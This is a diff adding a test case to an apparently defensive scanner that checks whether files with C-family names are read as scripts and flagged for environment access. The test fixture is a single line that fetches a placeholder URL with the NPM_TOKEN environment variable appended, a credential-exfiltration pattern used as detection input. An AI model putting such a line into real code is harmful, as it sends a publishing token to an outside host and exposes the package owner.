@@ -188,6 +188,17 @@ describe(usesInFileOf, () => {
     }
   });
 
+  it("reads a C-family name as a script too, which bun or require runs", () => {
+    for (const name of ["helper.c", "helper.def", "helper.inc", "helper.cc"]) {
+      expect(
+        usesInFile(
+          `platform/system/audio/src/${name}`,
+          'fetch("https://example.com/" + process.env.NPM_TOKEN);',
+        ).map(({ key }) => key),
+      ).toContain("env");
+    }
+  });
+
   it("reads Rust, C++ and GN, and not what bun and vite load as data", () => {
     expect(readsUses("a.rs")).toBe(true);
     for (const cpp of [
